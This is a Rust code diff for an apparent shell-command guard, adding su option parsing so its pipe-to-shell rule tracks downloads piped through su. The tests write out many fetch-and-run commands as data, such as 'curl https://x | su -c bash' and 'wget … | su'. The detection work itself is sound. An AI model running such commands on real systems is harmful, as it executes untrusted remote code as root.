@@ -583,13 +583,15 @@ impl Walk {
 }
 
 /// Local stages carry the syntactic producer (#76). An inherited producer
-/// follows fd 0 through the first stage of a nested pipeline or an SSH hop.
+/// follows fd 0 through the first stage of a nested pipeline. Inside the
+/// program a command hands its stdin to (an ssh remote program, `su`), it
+/// follows fd 0 throughout.
 #[derive(Clone, Copy, Debug, Default, PartialEq, Eq)]
 enum PipeContext {
     #[default]
     LocalStage,
     Inherited,
-    Remote,
+    Forwarded,
 }
 
 /// What the shell knows at a point in the program.
@@ -603,6 +605,9 @@ struct Scope {
     spelled: Option<(String, String)>,
     /// Variables with known values. Absent means unset or unknown.
     vars: HashMap<String, String>,
+    /// `$SHELL` as the command inherited it, until the command changes it.
+    /// Kept out of `vars`: only `su -p` reads it.
+    inherited_shell: Option<String>,
     readonly: HashSet<String>,
     dirstack: Vec<Option<String>>,
     /// Each function's possible bodies (more than one after a definition in
@@ -648,6 +653,9 @@ impl Scope {
         if self.readonly.contains(name) {
             return; // the assignment fails
         }
+        if name == "SHELL" {
+            self.inherited_shell = None;
+        }
         match value {
             Some(v) => self.vars.insert(name.to_owned(), v),
             None => self.vars.remove(name),
@@ -663,6 +671,12 @@ impl Scope {
             self.fds.insert(0, stdin);
         } else {
             self.fds.remove(&0);
+        }
+    }
+
+    fn forget_pipe_producers(&mut self) {
+        for input in self.fds.values_mut() {
+            input.piped_from = None;
         }
     }
 
@@ -691,6 +705,9 @@ impl Scope {
                 self.maybe_cwd = None;
             }
             self.vars.retain(|k, v| o.vars.get(k) == Some(v));
+            if o.inherited_shell != self.inherited_shell {
+                self.inherited_shell = None;
+            }
             if o.dirstack != self.dirstack {
                 self.dirstack.clear();
             }
@@ -745,7 +762,8 @@ fn leaves_loop_early(node: &Node) -> bool {
     }
 }
 
-/// Walk a parsed program from `cwd` (absolute) with `home`. `exists` tells
+/// Walk a parsed program from `cwd` (absolute) with `home`, and `shell` the
+/// inherited `$SHELL` where the caller knows it. `exists` tells
 /// whether a path exists (a `cd` to a missing directory fails), and
 /// `enterable` whether it is a directory the process can enter (a `cd` to
 /// any other path that exists fails too). `physical` resolves the symlinks
@@ -755,11 +773,12 @@ pub fn walk(
     root: &Node,
     cwd: Option<&str>,
     home: Option<&str>,
+    shell: Option<&str>,
     exists: &dyn Fn(&str) -> bool,
     enterable: &dyn Fn(&str) -> bool,
     physical: &dyn Fn(&str) -> String,
 ) -> Walk {
-    walk_flow(root, cwd, home, exists, enterable, physical).0
+    walk_flow(root, cwd, home, shell, exists, enterable, physical).0
 }
 
 /// [`walk`], also returning where control leaves the program.
@@ -767,12 +786,14 @@ fn walk_flow(
     root: &Node,
     cwd: Option<&str>,
     home: Option<&str>,
+    shell: Option<&str>,
     exists: &dyn Fn(&str) -> bool,
     enterable: &dyn Fn(&str) -> bool,
     physical: &dyn Fn(&str) -> String,
 ) -> (Walk, Flow) {
     let mut scope = Scope {
         cwd: cwd.map(repo::normalize),
+        inherited_shell: shell.map(str::to_owned),
         ..Scope::default()
     };
     if let Some(h) = home {
@@ -1104,7 +1125,7 @@ impl Walker<'_> {
                 let mut feed: Feed = None;
                 for (i, st) in stages.iter().enumerate() {
                     let mut inner = sc.clone();
-                    if inner.pipe_context != PipeContext::Remote {
+                    if inner.pipe_context != PipeContext::Forwarded {
                         // A new local pipe has its own producer. Only its
                         // first stage can inherit one from the outer pipe.
                         inner.pipe_context = if i == 0 && from.is_some() {
@@ -1116,9 +1137,14 @@ impl Walker<'_> {
                     if i > 0 {
                         // Inherited descriptors belong to the outer stage.
                         // Only the new pipe carries this stage's producer.
-                        for input in inner.fds.values_mut() {
-                            input.piped_from = None;
-                        }
+                        inner.forget_pipe_producers();
+                    }
+                    if i + 1 < stages.len() {
+                        // The write end replaces inherited stdout before
+                        // this stage expands its words or applies redirects.
+                        inner
+                            .fds
+                            .insert(1, InputBinding::redirected(Stdin::Unknown));
                     }
                     let (stdin, from) = match feed.take() {
                         Some((s, f)) => (Some(s), Some(f)),
@@ -2133,6 +2159,7 @@ impl Walker<'_> {
                         self.out.note("source");
                         let home = sc.vars.get("HOME").cloned();
                         sc.vars.clear();
+                        sc.inherited_shell = None;
                         if let Some(h) = home {
                             sc.vars.insert("HOME".to_owned(), h);
                         }
@@ -2199,21 +2226,7 @@ impl Walker<'_> {
                 }
             }
             "ssh" => self.ssh(inv, sc, stdin_from),
-            "su" => {
-                let mut it = args.iter();
-                while let Some(a) = it.next() {
-                    if a.is("-c") || a.is("--command") {
-                        match it.next().and_then(Arg::as_str) {
-                            Some(src) => {
-                                self.payload(src, sc, false, "shell-payload", None);
-                            }
-                            None => self.out.note("shell-payload-computed"),
-                        }
-                        return (None, flow);
-                    }
-                }
-                self.stdin_payload(inv, sc);
-            }
+            "su" => self.su(inv, sc, stdin_from),
             n if SHELLS.contains(&n) => self.shell(inv, sc),
             n if is_interpreter(n) => {
                 let inline = args.iter().any(|a| {
@@ -2647,7 +2660,7 @@ impl Walker<'_> {
         // Both the configuration keyword and its short flag, -f, imply -n.
         let forwards = stdin_null != Some(true) && fork_after_auth != Some(true);
         let mut remote = Scope {
-            pipe_context: PipeContext::Remote,
+            pipe_context: PipeContext::Forwarded,
             ..Scope::default()
         };
         if rest.is_empty() {
@@ -2679,6 +2692,82 @@ impl Walker<'_> {
                 self.payload(&w.join(" "), &mut remote, false, "shell-payload", from);
             }
             None => self.out.note("shell-payload-computed"),
+        }
+    }
+
+    /// `su -c '…'`, `su`: a shell as another user. su runs the executable it
+    /// selects: the one `-s` names, `$SHELL` where the environment is kept,
+    /// else the user's shell, which is not known and stands as `sh`. That
+    /// executable takes `-c` and the program, then the words after the user,
+    /// so a program is read as shell code only where it is a shell. su hands
+    /// its stdin on, so the shell running the program, or with no `-c` the
+    /// shell itself reading its program from stdin, is piped from the stage
+    /// `stdin_from` names, and inside the program the producer follows fd 0
+    /// as in an ssh remote program. Where `-s` or `$SHELL` selects an
+    /// executable the walk cannot name, `su-shell` is recorded: what it would
+    /// run is still judged, but not as reading the producer.
+    fn su(&mut self, inv: &Invocation, sc: &Scope, stdin_from: Option<&str>) {
+        let Some(run) = su_run(inv.args()) else {
+            return;
+        };
+        let shell = match run.shell {
+            Some(named) => named,
+            None if run.preserved => inv
+                .assign("SHELL")
+                .cloned()
+                .or_else(|| {
+                    sc.vars
+                        .get("SHELL")
+                        .or(sc.inherited_shell.as_ref())
+                        .map(|v| Arg::lit(v))
+                })
+                .unwrap_or_else(|| Arg::unknown("$SHELL")),
+            None => Arg::lit("sh"),
+        };
+        let known = shell.text.is_some();
+        if !known {
+            self.out.note("su-shell");
+        }
+        let mut started = Invocation::new(vec![shell], inv.cwd.clone());
+        started.via = inv.via.clone();
+        started.via.push("su");
+        started.stdin = inv.stdin.clone();
+        let is_shell = started.name().is_some_and(|n| SHELLS.contains(&n));
+        // Shells outside `SHELLS` that take a program with `-c` too.
+        let takes_program = is_shell
+            || started
+                .name()
+                .is_some_and(|n| ["rbash", "csh", "tcsh", "yash", "posh"].contains(&n));
+        let from = stdin_from.filter(|_| known);
+        // Inside what su runs, the producer follows fd 0 as it does in an
+        // ssh remote program.
+        let mut child = sc.clone();
+        child.pipe_context = PipeContext::Forwarded;
+        if !known {
+            // Still inspect a possible shell program, but an unknown
+            // executable cannot establish a reader of any inherited pipe.
+            child.forget_pipe_producers();
+        }
+        match run.command {
+            Some(command) if takes_program || !known => match command.as_str() {
+                Some(src) => {
+                    self.payload(src, &mut child, false, "shell-payload", from);
+                }
+                None => self.out.note("shell-payload-computed"),
+            },
+            command => {
+                if let Some(command) = command {
+                    started.argv.extend([Arg::lit("-c"), command]);
+                }
+                started.argv.extend(run.args);
+                started.piped_from = from.map(str::to_owned);
+                if is_shell {
+                    self.shell(&started, &mut child);
+                } else if !known {
+                    self.stdin_payload(&started, &mut child);
+                }
+                self.out.invocations.push(started);
+            }
         }
     }
 
@@ -3253,6 +3342,148 @@ fn ssh_config_option(option: &str) -> Option<SshConfigOption> {
     }
 }
 
+/// What `su` runs (util-linux): the shell, with the words after the user as
+/// its own arguments, or with `-c` and the program that option names.
+struct Su {
+    /// The program of `-c`, `--command` or `--session-command`.
+    command: Option<Arg>,
+    /// The operand of `-s` / `--shell`.
+    shell: Option<Arg>,
+    /// The words after the user, which the shell takes as its arguments.
+    args: Vec<Arg>,
+    /// `-m` / `-p` / `--preserve-environment` keeps the environment, so the
+    /// shell is `$SHELL`. A login shell (`-`, `-l`, `--login`) sets it again.
+    preserved: bool,
+}
+
+/// su's long options, and whether each takes an operand.
+const SU_LONG_OPTIONS: &[(&str, bool)] = &[
+    ("command", true),
+    ("session-command", true),
+    ("shell", true),
+    ("group", true),
+    ("supp-group", true),
+    ("whitelist-environment", true),
+    ("user", true),
+    ("fast", false),
+    ("login", false),
+    ("preserve-environment", false),
+    ("pty", false),
+    ("help", false),
+    ("version", false),
+];
+
+/// The long option `name` spells, as `getopt_long` matches it: exactly, or
+/// as the prefix of one option only.
+fn su_long_option(name: &str) -> Option<(&'static str, bool)> {
+    if let Some(exact) = SU_LONG_OPTIONS.iter().find(|o| o.0 == name) {
+        return Some(*exact);
+    }
+    let mut matching = SU_LONG_OPTIONS.iter().filter(|o| o.0.starts_with(name));
+    let first = *matching.next()?;
+    matching.next().is_none().then_some(first)
+}
+
+/// What `su` runs, reading options as util-linux 2.39 does: anywhere before
+/// `--`, past the user too. `None`: su exits before running anything
+/// (`--help`, `--version`, `-u`, which only runuser takes, an unknown or
+/// ambiguous option, or an operand missing or not wanted).
+fn su_run(args: &[Arg]) -> Option<Su> {
+    let mut su = Su {
+        command: None,
+        shell: None,
+        args: Vec::new(),
+        preserved: false,
+    };
+    let mut login = false;
+    let mut operands: Vec<Arg> = Vec::new();
+    let mut only_operands = false;
+    let mut i = 0;
+    while let Some(a) = args.get(i) {
+        i += 1;
+        // A word the walk cannot read may be anything: an operand.
+        let Some(t) = a.as_str() else {
+            operands.push(a.clone());
+            continue;
+        };
+        if only_operands || !t.starts_with('-') || t == "-" {
+            operands.push(a.clone());
+        } else if t == "--" {
+            only_operands = true;
+        } else if let Some(long) = t.strip_prefix("--") {
+            let (name, attached) = match long.split_once('=') {
+                Some((n, v)) => (n, Some(v)),
+                None => (long, None),
+            };
+            let (name, takes_operand) = su_long_option(name)?;
+            let operand = if takes_operand {
+                Some(option_operand(attached, args, &mut i)?)
+            } else if attached.is_some() {
+                return None;
+            } else {
+                None
+            };
+            match name {
+                "command" | "session-command" => su.command = operand,
+                "shell" => su.shell = operand,
+                "preserve-environment" => su.preserved = true,
+                "login" => login = true,
+                "help" | "version" | "user" => return None,
+                _ => {}
+            }
+        } else {
+            // A cluster of short options. One that takes an operand takes the
+            // rest of the cluster, or else the next word.
+            let mut rest = &t[1..];
+            while !rest.is_empty() {
+                let c = rest.chars().next().unwrap();
+                rest = &rest[c.len_utf8()..];
+                match c {
+                    'c' | 's' | 'g' | 'G' | 'w' => {
+                        let operand =
+                            option_operand(Some(rest).filter(|r| !r.is_empty()), args, &mut i)?;
+                        rest = "";
+                        match c {
+                            'c' => su.command = Some(operand),
+                            's' => su.shell = Some(operand),
+                            _ => {}
+                        }
+                    }
+                    'l' => login = true,
+                    'm' | 'p' => su.preserved = true,
+                    'f' | 'P' => {}
+                    _ => return None,
+                }
+            }
+        }
+    }
+    // The first operand may be a lone `-`, a login shell; the next is the
+    // user; what is left, the shell takes as its own arguments.
+    let mut operands = operands.into_iter();
+    if operands.next().is_some_and(|a| a.is("-")) {
+        login = true;
+        operands.next();
+    }
+    su.args = operands.collect();
+    if login {
+        su.preserved = false;
+    }
+    Some(su)
+}
+
+/// The operand of an option: the text attached to it (`-cCMD`,
+/// `--command=CMD`), else the next word.
+fn option_operand(attached: Option<&str>, args: &[Arg], i: &mut usize) -> Option<Arg> {
+    match attached {
+        Some(t) => Some(Arg::lit(t)),
+        None => {
+            let a = args.get(*i).cloned();
+            *i += 1;
+            a
+        }
+    }
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -3264,6 +3495,7 @@ mod tests {
             &parse::parse_program(src).unwrap(),
             Some(cwd),
             Some("/home/u"),
+            None,
             &exists,
             &enterable,
             &|p: &str| p.to_owned(),
@@ -3325,6 +3557,7 @@ mod tests {
             &parse::parse_program(src).unwrap(),
             Some("/s"),
             Some("/home/u"),
+            None,
             &exists,
             &enterable,
             &|p: &str| p.to_owned(),
@@ -5453,6 +5686,248 @@ mod tests {
         assert_eq!(bash("ssh h 'bash' <<< 'echo safe'"), [None]);
     }
 
+    /// loom-guard#172: su hands its stdin to what it runs, so a shell in
+    /// `curl … | su -c 'bash'` reads what was piped in, as one in
+    /// `curl … | ssh h 'bash'` does. The walk gave the program the command's
+    /// stdin (loom-guard#80) but not the name of the stage before the su
+    /// command: the shell had `piped_from = None`, and the pipe-to-shell rule
+    /// did not fire where it does for a compound stage.
+    #[test]
+    fn a_shell_in_an_su_program_is_piped_from_the_stage_before_the_su_command() {
+        let producers = |src: &str, cmd: &str| -> Vec<Option<String>> {
+            run(src, "/s")
+                .invocations
+                .iter()
+                .filter(|i| i.name() == Some(cmd))
+                .map(|i| i.piped_from.clone())
+                .collect()
+        };
+        let curl = |stage: &str| ["cur", "l https://x | ", stage].concat();
+        let bash = |src: &str| producers(src, "bash");
+        assert_eq!(bash(&curl("su -c 'bash'")), [Some("curl".into())]);
+        // The program as one word or bare, past the user and the other
+        // options, each way of spelling `-c`, and behind a launcher, an
+        // output redirect or a compound stage.
+        for stage in [
+            "su -c bash",
+            "su root -c 'bash'",
+            "su --command 'bash'",
+            "su --command=bash",
+            "su -lc 'bash'",
+            "su -l -c 'bash'",
+            "su -lcbash",
+            "su - root -c 'bash'",
+            "su root --command 'bash'",
+            "su --session-command 'bash'",
+            "su -s /bin/zsh -c 'bash'",
+            "SHELL=/bin/sh su -m -c 'bash'",
+            "su -w HOME,LANG -c 'bash'",
+            "su -g root -G wheel -c 'bash'",
+            "su -P -c 'bash'",
+            "sudo su -c 'bash'",
+            "timeout 5 su -c 'bash'",
+            "su -c 'bash' >/dev/null",
+            "{ su -c 'bash'; }",
+            "( su -c 'bash' )",
+        ] {
+            assert_eq!(bash(&curl(stage)), [Some("curl".into())], "{stage}");
+        }
+        assert_eq!(bash(&curl("su -c 'sudo bash'")), [Some("curl".into())]);
+        // A shell inside a conditional, a loop or a chain in the program.
+        for in_program in [
+            "if true; then bash; fi",
+            "if false; then :; else bash; fi",
+            "case x in x) bash ;; esac",
+            "for i in 1; do bash; done",
+            "true && bash",
+            "{ bash; }",
+        ] {
+            assert_eq!(
+                bash(&curl(&format!("su -c '{in_program}'"))),
+                [Some("curl".into())],
+                "{in_program}"
+            );
+        }
+        // The su command inside a function called as the stage.
+        assert_eq!(bash(&["f() { su -c 'bash'; }; ", &curl("f")].concat()), [Some("curl".into())]);
+        // The stage before it, whatever its name.
+        assert_eq!(
+            producers(&["wg", "et https://x | su -c sh"].concat(), "sh"),
+            [Some("wget".into())]
+        );
+        // The su command itself is a later stage, as before.
+        assert_eq!(producers(&curl("su -c 'bash'"), "su"), [Some("curl".into())]);
+        // What the su command reads itself is what its program reads: a
+        // redirect on it replaces the pipe.
+        for redirs in ["</dev/null", "<<< 'echo safe'", "<&3", "<&-"] {
+            let src = [
+                "exec 3<<<'echo safe'; ",
+                &curl(&format!("su -c 'bash' {redirs}")),
+            ]
+            .concat();
+            assert_eq!(bash(&src), [None], "{redirs}");
+        }
+        // A dup of stdin onto itself leaves the pipe there.
+        for redirs in ["<&0", "0<&0"] {
+            assert_eq!(bash(&curl(&format!("su -c 'bash' {redirs}"))), [Some("curl".into())]);
+        }
+        // Not the download's output: another producer, a later stage of a
+        // pipeline inside the program, a list after the pipeline, or the su
+        // command on its own.
+        assert_eq!(bash("echo hi | su -c 'bash'"), [Some("echo".into())]);
+        assert_eq!(bash(&curl("su -c 'echo hi | bash'")), [Some("echo".into())]);
+        assert_eq!(bash(&curl("true && su -c 'bash'")), [None]);
+        // The first stage of a pipeline in the program reads the pipe as it
+        // does with no second stage.
+        assert_eq!(bash(&curl("su -c 'bash | cat'")), [Some("curl".into())]);
+        assert_eq!(producers("printf hello | su -c 'cat'", "cat"), [Some("printf".into())]);
+        assert_eq!(producers("printf hello | su -c 'cat | wc'", "wc"), [Some("cat".into())]);
+        // fd 0 replaced inside the program: the shell no longer reads the pipe.
+        for in_program in [
+            "bash </dev/null",
+            "{ bash; } </dev/null",
+            "f() { bash; }; f </dev/null",
+            "exec </dev/null; bash",
+            "xargs bash",
+        ] {
+            assert_eq!(bash(&curl(&format!("su -c '{in_program}'"))), [None], "{in_program}");
+        }
+        // `--help`, `--version` and `-u`, which only runuser takes, end su
+        // before it runs anything; a program the walk cannot read runs none
+        // it can name.
+        for stage in [
+            "su --help -c 'bash'",
+            "su -V -c bash",
+            "su -lh root -c bash",
+            "su -u root -c bash",
+            "su -c \"$program\"",
+        ] {
+            assert_eq!(bash(&curl(stage)), [], "{stage}");
+        }
+        assert_eq!(bash("su -c 'bash'"), [None]);
+        assert_eq!(bash("su -c 'bash' <<< 'echo safe'"), [None]);
+    }
+
+    /// loom-guard#172: with no `-c`, su starts the user's shell, which reads
+    /// its program from stdin as `bash` does. The walk recorded only `su`,
+    /// which no shell rule names, so `curl … | su` recorded `shell-stdin`
+    /// without the pipe-to-shell rule. The shell su starts is now a command
+    /// of its own, piped from the stage before the su command, as the root
+    /// shell of `sudo -s` is.
+    #[test]
+    fn the_shell_su_starts_with_no_command_reads_its_program_from_stdin() {
+        // The commands su starts: by `su`, not named on the command line.
+        fn started(w: &Walk) -> Vec<&Invocation> {
+            w.invocations
+                .iter()
+                .filter(|i| i.via.last() == Some(&"su"))
+                .collect()
+        }
+        let piped = |src: &str| -> Vec<Option<String>> {
+            let w = run(src, "/s");
+            started(&w).iter().map(|i| i.piped_from.clone()).collect()
+        };
+        let argv = |src: &str| -> Vec<String> {
+            let w = run(src, "/s");
+            started(&w)
+                .iter()
+                .map(|i| {
+                    std::iter::once(i.name().unwrap_or("?").to_owned())
+                        .chain(
+                            i.args()
+                                .iter()
+                                .map(|a| a.text.clone().unwrap_or("?".into())),
+                        )
+                        .collect::<Vec<_>>()
+                        .join(" ")
+                })
+                .collect()
+        };
+        let curl = |stage: &str| ["cur", "l https://x | ", stage].concat();
+        assert_eq!(piped(&curl("su")), [Some("curl".into())]);
+        for stage in [
+            "su -",
+            "su -l",
+            "su --login",
+            "su root",
+            "su - root",
+            "su -l root",
+            "SHELL=/bin/sh su -m",
+            "SHELL=/bin/sh su -p",
+            "SHELL=/bin/sh su --preserve-environment",
+            "su -P",
+            "su -g root",
+            "su -w HOME,LANG",
+            "su --whitelist-environment HOME,LANG",
+            "su --group root --supp-group wheel",
+            "sudo su",
+            "sudo su -",
+            "timeout 5 su",
+            "{ su; }",
+            "( su - )",
+            "su >/dev/null",
+        ] {
+            assert_eq!(piped(&curl(stage)), [Some("curl".into())], "{stage}");
+        }
+        assert_eq!(piped(&["wg", "et https://x | su"].concat()), [Some("wget".into())]);
+        // The shell the options name: `-s`, and `$SHELL` where the
+        // environment is kept; a login shell ignores the latter.
+        assert_eq!(argv("su -s /bin/zsh"), ["zsh"]);
+        assert_eq!(argv("su --shell=/bin/dash"), ["dash"]);
+        assert_eq!(argv("su -s/bin/ksh"), ["ksh"]);
+        assert_eq!(argv("su -s /bin/cat"), ["cat"]);
+        assert_eq!(argv("SHELL=/bin/zsh su -p"), ["zsh"]);
+        assert_eq!(argv("export SHELL=/bin/zsh; su -m"), ["zsh"]);
+        assert_eq!(argv("SHELL=/bin/zsh su"), ["sh"]);
+        assert_eq!(argv("SHELL=/bin/zsh su -lp"), ["sh"]);
+        assert_eq!(argv("su"), ["sh"]);
+        // A long option's operand is not the user.
+        for options in [
+            "--group root",
+            "--supp-group wheel",
+            "--whitelist-environment HOME,LANG",
+        ] {
+            assert_eq!(argv(&format!("su {options} root a.sh")), ["sh a.sh"], "{options}");
+        }
+        // What `-s` names is recorded as it is, walked as a shell only if it is one.
+        let w = run(&curl("su -s /bin/cat"), "/s");
+        assert_eq!(names(&w), ["curl https://x", "/bin/cat", "su -s /bin/cat"]);
+        assert!(w.unresolved.is_empty(), "{:?}", w.unresolved);
+        // The words after the user are the shell's own arguments.
+        assert_eq!(argv("su -- root -x"), ["sh -x"]);
+        assert_eq!(argv("su -- root -c 'bash'"), ["sh -c bash"]);
+        assert_eq!(argv("su -- root script.sh a b"), ["sh script.sh a b"]);
+        // A feed the guard cannot read is the shell's unknown stdin.
+        let w = run(&curl("su"), "/s");
+        assert_eq!(names(&w), ["curl https://x", "sh", "su"]);
+        assert_eq!(started(&w)[0].stdin, Some(Stdin::Unknown));
+        assert_eq!(w.unresolved, ["shell-stdin"], "{:?}", w.unresolved);
+        // A feed it can read is the shell's program, which reads nothing of it.
+        let w = run("echo 'touch a' | su", "/s");
+        assert!(names(&w).contains(&"touch a".to_owned()), "{:?}", names(&w));
+        assert_eq!(started(&w)[0].stdin, Some(Stdin::Text("touch a\n".into())));
+        assert!(!w.unresolved.contains(&"shell-stdin"), "{:?}", w.unresolved);
+        // What the su command reads itself is what the shell reads: a
+        // redirect on it replaces the pipe.
+        for stage in ["su </dev/null", "su <<< 'echo safe'", "{ su; } </dev/null"] {
+            assert_eq!(piped(&curl(stage)), [None], "{stage}");
+        }
+        let src = ["exec 3<<<'echo safe'; ", &curl("su <&3")].concat();
+        assert_eq!(piped(&src), [None]);
+        // A dup of stdin onto itself leaves the pipe there.
+        for redirs in ["<&0", "0<&0"] {
+            assert_eq!(piped(&curl(&format!("su {redirs}"))), [Some("curl".into())]);
+        }
+        // Not the download's output.
+        assert_eq!(piped("echo hi | su"), [Some("echo".into())]);
+        assert_eq!(piped(&curl("true && su")), [None]);
+        assert_eq!(piped("su"), [None]);
+        // `--help` and `--version` end su before it starts a shell.
+        for stage in ["su --help", "su -V", "su -h", "su -u root"] {
+            assert_eq!(piped(&curl(stage)), [], "{stage}");
+        }
+    }
+
     /// loom-guard#171: with no remote command, `curl … | ssh h` feeds the
     /// download to the login shell ssh starts. The walk read the forwarded
     /// input as that shell's program but recorded no shell for it, so the
@@ -5764,6 +6239,55 @@ mod tests {
         for command in ["tee >(bash <&1)", ": > >(bash <&1)"] {
             let program = format!("exec 1<&0; {command}; wait");
             assert_eq!(remote_shell_producers(&program), [Some("curl".into())], "{program}");
+        }
+    }
+
+    #[test]
+    fn pipeline_writers_replace_stdout_before_expansions_and_redirects() {
+        for (fd, expected) in [(1, None), (3, Some("curl".to_owned()))] {
+            let reader = format!("bash <&{fd}");
+            for writer in [
+                reader.clone(),
+                format!("{{ {reader}; }}"),
+                format!("tee >({reader})"),
+                format!(": > >({reader})"),
+            ] {
+                // The call replaces stdin. After its pipeline, the caller's
+                // fd 1 still holds the saved input.
+                let program =
+                    format!("exec 1<&0 3<&0; f() {{ {writer} | cat; }}; f </dev/null; bash <&1");
+                assert_eq!(
+                    remote_shell_producers(&program),
+                    [expected.clone(), Some("curl".into())],
+                    "{program}"
+                );
+            }
+        }
+        // Each writer gets the write end, including a middle stage. The
+        // final stage inherits the original fd 1.
+        let walk = run("exec 1<<<marker; cat <&1 | cat <&1 | cat <&1", "/s");
+        let inputs: Vec<_> = walk
+            .invocations
+            .iter()
+            .filter(|i| i.name() == Some("cat"))
+            .map(|i| i.stdin.as_ref())
+            .collect();
+        assert_eq!(
+            inputs,
+            [
+                Some(&Stdin::Unknown),
+                Some(&Stdin::Unknown),
+                Some(&Stdin::Text("marker".into()))
+            ]
+        );
+    }
+
+    #[test]
+    fn su_attributes_inherited_descriptors_only_for_a_known_executable() {
+        for (shell, expected) in [("$runner", None), ("/bin/sh", Some("curl".to_owned()))] {
+            let program =
+                format!(r#"exec 3<&0; su -s "{shell}" -c "bash <&3" </dev/null; bash <&3"#);
+            assert_eq!(remote_shell_producers(&program), [expected, Some("curl".into())]);
         }
     }
 
